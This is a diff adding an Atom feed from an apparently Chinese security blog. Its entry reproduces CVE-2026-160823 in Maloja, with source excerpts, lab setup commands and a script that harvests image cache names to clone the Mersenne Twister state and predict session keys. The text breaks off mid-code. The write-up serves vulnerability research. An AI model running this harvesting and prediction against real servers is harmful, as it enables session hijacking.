@@ -1,0 +1,276 @@
+<?xml version="1.0"?>
+<feed xmlns="http://www.w3.org/2005/Atom">
+    <id>https://blog.wxl.pw</id>
+    <title>娃娃团队 • Posts by &#34;python&#34; tag</title>
+    <link href="https://blog.wxl.pw" />
+    <updated>2026-12-31T23:46:36.000Z</updated>
+    <category term="重置" />
+    <category term="Adminer" />
+    <category term="PostgreSQL" />
+    <category term="PDO" />
+    <category term="libpq" />
+    <category term="OpenSSL" />
+    <category term="NUL byte" />
+    <category term="RCE" />
+    <category term="漏洞复现" />
+    <category term="CVE-2026-159651" />
+    <category term="anacron" />
+    <category term="供应链后门" />
+    <category term="恶意代码分析" />
+    <category term="漏洞分析" />
+    <category term="CVE-2026-133554" />
+    <category term="Ash" />
+    <category term="Elixir" />
+    <category term="授权绕过" />
+    <category term="CVE-2026-143665" />
+    <category term="Linux内核" />
+    <category term="BLKSECDISCARD" />
+    <category term="页缓存" />
+    <category term="块设备" />
+    <category term="CVE-2026-159595" />
+    <category term="BlueZ" />
+    <category term="SDP" />
+    <category term="堆越界" />
+    <category term="Cacti" />
+    <category term="nginx" />
+    <category term="PHP-FPM" />
+    <category term="CVE-2026-160227" />
+    <category term="CodeFever" />
+    <category term="TOTP" />
+    <category term="session" />
+    <category term="CVE-2026-157840" />
+    <category term="TCP/IP" />
+    <category term="IPv6" />
+    <category term="CVE-2026-161349" />
+    <category term="Cua" />
+    <category term="OCI" />
+    <category term="沙箱逃逸" />
+    <category term="CVE-2026-157642" />
+    <category term="CVE-2026-145930" />
+    <category term="kTLS" />
+    <category term="page-cache" />
+    <category term="CVE-2026-159443" />
+    <category term="facileManager" />
+    <category term="SQL注入" />
+    <category term="补丁绕过" />
+    <category term="CVE-2026-159194" />
+    <category term="Forgejo" />
+    <category term="Git" />
+    <category term="pull_request_target" />
+    <category term="Actions" />
+    <category term="Gitea" />
+    <category term="CVE-2026-142621" />
+    <category term="Grafana" />
+    <category term="Go" />
+    <category term="数据竞争" />
+    <category term="CVE-2026-160777" />
+    <category term="HaloPSA" />
+    <category term="认证绕过" />
+    <category term="CVE-2026-159626" />
+    <category term="HAProxy" />
+    <category term="OCSP" />
+    <category term="堆溢出" />
+    <category term="ASan" />
+    <category term="TLS指纹" />
+    <category term="JA4" />
+    <category term="JA3" />
+    <category term="HTTP/2" />
+    <category term="指纹识别" />
+    <category term="CVE-2026-159625" />
+    <category term="Kamailio" />
+    <category term="栈溢出" />
+    <category term="SIP" />
+    <category term="CVE-2026-162296" />
+    <category term="kamal-proxy" />
+    <category term="反向代理" />
+    <category term="路径规范化" />
+    <category term="CVE-2026-162295" />
+    <category term="CVE-2026-73246" />
+    <category term="Kestra" />
+    <category term="Micronaut" />
+    <category term="管理端口" />
+    <category term="CVE-2026-160222" />
+    <category term="kotori" />
+    <category term="InfluxDB" />
+    <category term="CVE-2026-160823" />
+    <category term="Maloja" />
+    <category term="Mersenne Twister" />
+    <category term="随机数预测" />
+    <category term="Python" />
+    <category term="GHSA-pq3h-rv34-34rm" />
+    <category term="PRNG" />
+    <category term="CVE-2026-160951" />
+    <category term="Memos" />
+    <category term="CEL" />
+    <category term="SQLite" />
+    <category term="CVE-2026-162164" />
+    <category term="Meteor" />
+    <category term="NoSQL注入" />
+    <category term="盲注" />
+    <category term="Mojolicious" />
+    <category term="Perl" />
+    <category term="HTTP" />
+    <category term="CVE" />
+    <category term="n8n" />
+    <category term="Node.js" />
+    <category term="isolated-vm" />
+    <category term="CVE-2026-75585" />
+    <category term="NASA CryptoLib" />
+    <category term="base64" />
+    <category term="KMC" />
+    <category term="整数截断" />
+    <category term="CVE-2026-142748" />
+    <category term="IIS" />
+    <category term="ASP.NET" />
+    <category term="NetBird" />
+    <category term="Linux" />
+    <category term="TLS 1.3" />
+    <category term="CVE-2026-141128" />
+    <category term="事件驱动" />
+    <category term="CVE-2026-161188" />
+    <category term="Nginx UI" />
+    <category term="cosy" />
+    <category term="node-forge" />
+    <category term="X.509" />
+    <category term="证书校验" />
+    <category term="CVE-2026-161164" />
+    <category term="JavaScript" />
+    <category term="CVE-2026-143945" />
+    <category term="V8" />
+    <category term="UAF" />
+    <category term="openDCIM" />
+    <category term="CVE-2026-162566" />
+    <category term="LDAP" />
+    <category term="PHP" />
+    <category term="文件上传" />
+    <category term="CVE-2026-107495" />
+    <category term="CVE-2026-72896" />
+    <category term="OpenWrt" />
+    <category term="uhttpd" />
+    <category term="libubox" />
+    <category term="越界写" />
+    <category term="CVE-2026-162399" />
+    <category term="Pacemaker" />
+    <category term="resource-agents" />
+    <category term="Redis" />
+    <category term="Parse Server" />
+    <category term="Pendlock" />
+    <category term="免杀对抗" />
+    <category term="环境密钥" />
+    <category term="Proxmox" />
+    <category term="spiceterm" />
+    <category term="CVE-2026-157312" />
+    <category term="CVE-2026-157311" />
+    <category term="CVE-2026-157310" />
+    <category term="整数溢出" />
+    <category term="CVE-2026-162564" />
+    <category term="Ravada" />
+    <category term="OIDC" />
+    <category term="CVE-2026-160913" />
+    <category term="rdiffweb" />
+    <category term="路径穿越" />
+    <category term="符号链接" />
+    <category term="Samba" />
+    <category term="CVE-2026-125632" />
+    <category term="堆越界读" />
+    <category term="DCE/RPC" />
+    <category term="CVE-2026-126983" />
+    <category term="CVE-2026-160967" />
+    <category term="TestLink" />
+    <category term="代码注入" />
+    <category term="安装器" />
+    <category term="CVE-2018-7466" />
+    <category term="CVE-2026-143204" />
+    <category term="CVE-2026-143466" />
+    <category term="Use-After-Rebirth" />
+    <category term="CVE-2026-160591" />
+    <category term="Vim" />
+    <category term="modeline" />
+    <category term="sandbox" />
+    <category term="wolfSSL" />
+    <category term="X509_verify_cert" />
+    <category term="证书链" />
+    <category term="系统" />
+    <category term="更新" />
+    <category term="蓝屏" />
+    <category term="声音" />
+    <category term="网络" />
+    <category term="重装" />
+    <category term="线路" />
+    <entry>
+        <id>https://blog.wxl.pw/2026/12/31/maloja-cacheimages-mt19937-session-key-cve-2026-160823/</id>
+        <title>156 个图片文件名，能算出 Maloja 的下一个会话密钥（CVE-2026-160823）</title>
+        <link rel="alternate" href="https://blog.wxl.pw/2026/12/31/maloja-cacheimages-mt19937-session-key-cve-2026-160823/"/>
+        <content type="html">&lt;h2 id=&#34;156-个图片文件名能算出-maloja-的下一个会话密钥&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#156-个图片文件名能算出-maloja-的下一个会话密钥&#34;&gt;#&lt;/a&gt; 156 个图片文件名，能算出 Maloja 的下一个会话密钥&lt;/h2&gt;
+&lt;p&gt;Maloja 是自托管的听歌记录服务，Python 写的，单进程跑 Bottle 加 SQLite。它兼容 &lt;span class=&#34;exturl&#34; data-url=&#34;aHR0cDovL0xhc3QuZm0=&#34;&gt;Last.fm&lt;/span&gt; 的 Audioscrobbler 2.0 接口：scrobbler 插件先调  &lt;code&gt;auth.getMobileSession&lt;/code&gt;  换一个 64 字符的会话密钥，之后的  &lt;code&gt;track.scrobble&lt;/code&gt;  就认这个  &lt;code&gt;sk&lt;/code&gt; 。3.2.12 的  &lt;code&gt;generate_key()&lt;/code&gt;  用  &lt;code&gt;random.choice&lt;/code&gt;  逐字符拼密钥，而进程里同一台 Mersenne Twister 还在给图片缓存起名字： &lt;code&gt;dl_image()&lt;/code&gt;  里  &lt;code&gt;&#39;%030x&#39; % random.getrandbits(128)&lt;/code&gt; ，这个名字会出现在任何人都能读到的  &lt;code&gt;GET /image?artist_id=N&lt;/code&gt;  的 307 Location 里。&lt;/p&gt;
+&lt;p&gt;公告 GHSA-pq3h-rv34-34rm（CVE-2026-160823）把这条链讲完了：收 156 个  &lt;code&gt;/cacheimages/&lt;/code&gt;  名字，untemper 出 624 个 32 位输出，就能预测下一个会话密钥。这次在本地把 3.2.12 和 3.2.13 的源码各跑了一遍完整流程，也把 3.2.13 的补丁逐行对了一遍：会话密钥换成  &lt;code&gt;secrets&lt;/code&gt;  了， &lt;code&gt;/cacheimages&lt;/code&gt;  这条泄露口原样留着，克隆状态、预测后面五个名字，在 3.2.13 上都还成立。&lt;/p&gt;
+&lt;a id=&#34;more&#34;&gt;&lt;/a&gt;
+&lt;h2 id=&#34;泄露的那一行&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#泄露的那一行&#34;&gt;#&lt;/a&gt; 泄露的那一行&lt;/h2&gt;
+&lt;p&gt;问题出在  &lt;code&gt;maloja/images.py&lt;/code&gt;  第 169 行的  &lt;code&gt;dl_image()&lt;/code&gt; ，缓存一张艺术家或专辑图片时，生成的文件名就是一个 128 位随机数：&lt;/p&gt;
+&lt;figure class=&#34;highlight python&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# maloja/images.py:169（v3.2.12 / v3.2.13 都一样）&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;targetname = &lt;span class=&#34;string&#34;&gt;&amp;#x27;%030x&amp;#x27;&lt;/span&gt; % random.getrandbits(&lt;span class=&#34;number&#34;&gt;128&lt;/span&gt;)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;targetpath = data_dir[&lt;span class=&#34;string&#34;&gt;&amp;#x27;cache&amp;#x27;&lt;/span&gt;](&lt;span class=&#34;string&#34;&gt;&amp;#x27;images&amp;#x27;&lt;/span&gt;,targetname)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;with&lt;/span&gt; open(targetpath,&lt;span class=&#34;string&#34;&gt;&amp;#x27;wb&amp;#x27;&lt;/span&gt;) &lt;span class=&#34;keyword&#34;&gt;as&lt;/span&gt; fd:&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    fd.write(data)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;return&lt;/span&gt; os.path.join(&lt;span class=&#34;string&#34;&gt;&amp;quot;/cacheimages&amp;quot;&lt;/span&gt;,targetname)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;这个返回值会存进缓存表的  &lt;code&gt;localproxyurl&lt;/code&gt;  列（ &lt;code&gt;images.py:115&lt;/code&gt;  的  &lt;code&gt;set_image_in_cache()&lt;/code&gt;  里调  &lt;code&gt;dl_image()&lt;/code&gt; ），然后  &lt;code&gt;server.py:120&lt;/code&gt;  的  &lt;code&gt;dynamic_image()&lt;/code&gt;  处理  &lt;code&gt;GET /image?artist_id=N&lt;/code&gt;  时，查缓存命中就  &lt;code&gt;redirect(result[&#39;value&#39;], 307)&lt;/code&gt; 。跳转目标形如  &lt;code&gt;/cacheimages/5ec6c587d07269f2d52c215fc48e8024&lt;/code&gt; ，页面不用登录， &lt;code&gt;Location&lt;/code&gt;  头里就是那 128 位。&lt;/p&gt;
+&lt;p&gt;另一半在  &lt;code&gt;maloja/apis/audioscrobbler.py:43&lt;/code&gt;  的  &lt;code&gt;generate_key()&lt;/code&gt; ：&lt;/p&gt;
+&lt;figure class=&#34;highlight python&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# maloja/apis/audioscrobbler.py:43-51（v3.2.12）&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;function&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;def&lt;/span&gt; &lt;span class=&#34;title&#34;&gt;generate_key&lt;/span&gt;(&lt;span class=&#34;params&#34;&gt;self,client&lt;/span&gt;):&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    key = &lt;span class=&#34;string&#34;&gt;&amp;quot;&amp;quot;&lt;/span&gt;.join(&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        str(&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;            random.choice(&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;                list(range(&lt;span class=&#34;number&#34;&gt;10&lt;/span&gt;)) + list(&lt;span class=&#34;string&#34;&gt;&amp;quot;abcdefghijklmnopqrstuvwxyz&amp;quot;&lt;/span&gt;) +&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;                list(&lt;span class=&#34;string&#34;&gt;&amp;quot;ABCDEFGHIJKLMNOPQRSTUVWXYZ&amp;quot;&lt;/span&gt;))) &lt;span class=&#34;keyword&#34;&gt;for&lt;/span&gt; _ &lt;span class=&#34;keyword&#34;&gt;in&lt;/span&gt; range(&lt;span class=&#34;number&#34;&gt;64&lt;/span&gt;))&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    self.mobile_sessions[key] = client&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;return&lt;/span&gt; key&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;两个地方用的是同一个模块级  &lt;code&gt;random.Random&lt;/code&gt;  实例，一份状态。 &lt;code&gt;random.choice&lt;/code&gt;  的 64 次抽选和  &lt;code&gt;getrandbits(128)&lt;/code&gt;  的 4 个 word 在同一条输出流上排队。&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2027/01/1798759535258-ebuxs-fig1_chain.png?v=4&#34; alt=&#34;攻击链：匿名访问 /artist 页面触发图片解析，/image 的 307 给出 /cacheimages 名字，156 个名字 untemper 出 MT 状态，预测会话密钥并写入 scrobble&#34; /&gt;&lt;/p&gt;
+&lt;h2 id=&#34;本地起一个假-deezer&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#本地起一个假-deezer&#34;&gt;#&lt;/a&gt; 本地起一个假 Deezer&lt;/h2&gt;
+&lt;p&gt;环境是 Debian 13，机器上没有 docker，就用 Python 3.12 的 venv 直接从源码跑 v3.2.12 和 v3.2.13 两个 tag， &lt;code&gt;MALOJA_DATA_DIRECTORY&lt;/code&gt;  各指一个空目录， &lt;code&gt;MALOJA_SKIP_SETUP=yes&lt;/code&gt;  跳过交互式安装，其余全默认。&lt;/p&gt;
+&lt;p&gt;Maloja 取图会请求 Deezer： &lt;code&gt;api.deezer.com/search?q=&amp;lt;artist&amp;gt;&lt;/code&gt;  拿  &lt;code&gt;picture_medium&lt;/code&gt; ，再下载  &lt;code&gt;img.dzcdn.net&lt;/code&gt;  上的文件。为了不接外网，起了个本地 HTTPS 替身：&lt;/p&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;ip addr add 44.44.44.10/32 dev lo&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;built_in&#34;&gt;printf&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;&amp;#x27;44.44.44.10 api.deezer.com\n44.44.44.10 img.dzcdn.net\n&amp;#x27;&lt;/span&gt; &amp;gt;&amp;gt; /etc/hosts&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# 自签一张 CA，签 leaf（SAN=api.deezer.com,img.dzcdn.net），替身服务监听 44.44.44.10:443&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;选 44.44.44.10 是因为  &lt;code&gt;dl_image()&lt;/code&gt;  外面套了一层  &lt;code&gt;requests_hardened&lt;/code&gt; ： &lt;code&gt;ip_filter_enable=True&lt;/code&gt; 、 &lt;code&gt;ip_filter_allow_loopback_ips=False&lt;/code&gt; ，回环和私网地址（包括 203.0.113.0/24 这种文档段，Python 的  &lt;code&gt;ipaddress&lt;/code&gt;  判为 private）都会被拒，得用一个  &lt;code&gt;is_global&lt;/code&gt;  的地址。&lt;/p&gt;
+&lt;p&gt;启动时踩了一个坑：shell 环境里带着  &lt;code&gt;HTTPS_PROXY=http://127.0.0.1:7890&lt;/code&gt; ， &lt;code&gt;requests&lt;/code&gt;  把 Deezer 请求丢给了代理，日志里只留下一句  &lt;code&gt;Error getting artist image from Deezer: An SSL error occurred.&lt;/code&gt; ，图片解析失败， &lt;code&gt;/image&lt;/code&gt;  永远回 503 占位图。 &lt;code&gt;requests&lt;/code&gt;  和  &lt;code&gt;requests_hardened&lt;/code&gt;  都会读环境变量，启动时把代理环境清掉就行：&lt;/p&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;built_in&#34;&gt;exec&lt;/span&gt; env -u HTTP_PROXY -u HTTPS_PROXY -u ALL_PROXY -u http_proxy -u https_proxy -u all_proxy \&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  MALOJA_DATA_DIRECTORY=/srv/maloja-lab/data312 MALOJA_SKIP_SETUP=yes \&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  MALOJA_PORT=42011 REQUESTS_CA_BUNDLE=/srv/maloja-lab/ca/ca.pem \&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  venv312/bin/python -m maloja run&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;h2 id=&#34;160-个名字320-个请求&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#160-个名字320-个请求&#34;&gt;#&lt;/a&gt; 160 个名字，320 个请求&lt;/h2&gt;
+&lt;p&gt;先用 owner 的 API key 往  &lt;code&gt;/apis/mlj_1/newscrobble&lt;/code&gt;  POST 170 条记录，造出  &lt;code&gt;Artist001&lt;/code&gt; … &lt;code&gt;Artist170&lt;/code&gt; ，图片缓存是空的。然后匿名侧对每个 artist 做两件事： &lt;code&gt;GET /artist?artist=Artist%03d&lt;/code&gt;  触发  &lt;code&gt;images.get_artist_image()&lt;/code&gt;  把解析任务丢进 resolver 线程池；轮询  &lt;code&gt;GET /image?artist_id=N&lt;/code&gt; ，遇到 307 就把  &lt;code&gt;Location&lt;/code&gt;  里的 hex 抄下来。&lt;/p&gt;
+&lt;figure class=&#34;highlight python&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# 匿名侧：不跟随跳转，只读 Location&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;op = urllib.request.build_opener(NoRedirect)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;op.open(B + &lt;span class=&#34;string&#34;&gt;&amp;quot;/artist?artist=Artist%03d&amp;quot;&lt;/span&gt; % aid)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;while&lt;/span&gt; &lt;span class=&#34;literal&#34;&gt;True&lt;/span&gt;:&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    s, h, _ = get(&lt;span class=&#34;string&#34;&gt;&amp;quot;/image?artist_id=%d&amp;quot;&lt;/span&gt; % aid)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    m = re.search(&lt;span class=&#34;string&#34;&gt;r&amp;quot;/cacheimages/([0-9a-f]+)&amp;quot;&lt;/span&gt;, h.get(&lt;span class=&#34;string&#34;&gt;&amp;quot;Location&amp;quot;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;quot;&amp;quot;&lt;/span&gt;))&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt; s == &lt;span class=&#34;number&#34;&gt;307&lt;/span&gt; &lt;span class=&#34;keyword&#34;&gt;and&lt;/span&gt; m:&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;        names.append(m.group(&lt;span class=&#34;number&#34;&gt;1&lt;/span&gt;)); &lt;span class=&#34;keyword&#34;&gt;break&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    time.sleep(&lt;span class=&#34;number&#34;&gt;0.5&lt;/span&gt;)&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;160 个艺术家跑完的结果：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;collected 160/160  elapsed 320.9s  reqs 320&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;collected 160 names in 320.9s, 320 requests&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;first name: 2be6801d399accea59874c3255702a1e&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;每个 artist 刚好 2 个请求，2.0 秒：Deezer 提供方在  &lt;code&gt;thirdparty/__init__.py&lt;/code&gt;  里查完一次会  &lt;code&gt;time.sleep(1)&lt;/code&gt; ，而且  &lt;code&gt;thirdpartylock&lt;/code&gt;  把解析串行化，多开线程也快不了。160 个名字 320 个请求，对一个匿名访问者来说没什么门槛。&lt;/p&gt;
+&lt;h2 id=&#34;156-个名字拼出-624-个-word&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#156-个名字拼出-624-个-word&#34;&gt;#&lt;/a&gt; 156 个名字拼出 624 个 word&lt;/h2&gt;
+&lt;p&gt;每个名字是 32 个 hex，就是一次  &lt;code&gt;random.getrandbits(128)&lt;/code&gt; 。CPython 在 k&amp;gt;32 时把抽到的 32 位 word 从低位往高位填，先抽到的落在最低 32 位。用  &lt;code&gt;random.Random&lt;/code&gt;  自己验一遍：&lt;/p&gt;
+&lt;figure class=&#34;highlight python&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;11&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;12&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;13&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;14&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;15&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;16&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;17&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;import&lt;/span&gt; random&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;function&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;def&lt;/span&gt; &lt;span class=&#34;title&#34;&gt;temper&lt;/span&gt;(&lt;span class=&#34;params&#34;&gt;y&lt;/span&gt;):&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    y ^= y &amp;gt;&amp;gt; &lt;span class=&#34;number&#34;&gt;11&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    y ^= (y &amp;lt;&amp;lt; &lt;span class=&#34;number&#34;&gt;7&lt;/span&gt;) &amp;amp; &lt;span class=&#34;number&#34;&gt;0x9d2c5680&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    y ^= (y &amp;lt;&amp;lt; &lt;span class=&#34;number&#34;&gt;15&lt;/span&gt;) &amp;amp; &lt;span class=&#34;number&#34;&gt;0xefc60000&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    y ^= y &amp;gt;&amp;gt; &lt;span class=&#34;number&#34;&gt;18&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;keyword&#34;&gt;return&lt;/span&gt; y &amp;amp; &lt;span class=&#34;number&#34;&gt;0xffffffff&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;r = random.Random(&lt;span class=&#34;number&#34;&gt;12345&lt;/span&gt;)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;r.getrandbits(&lt;span 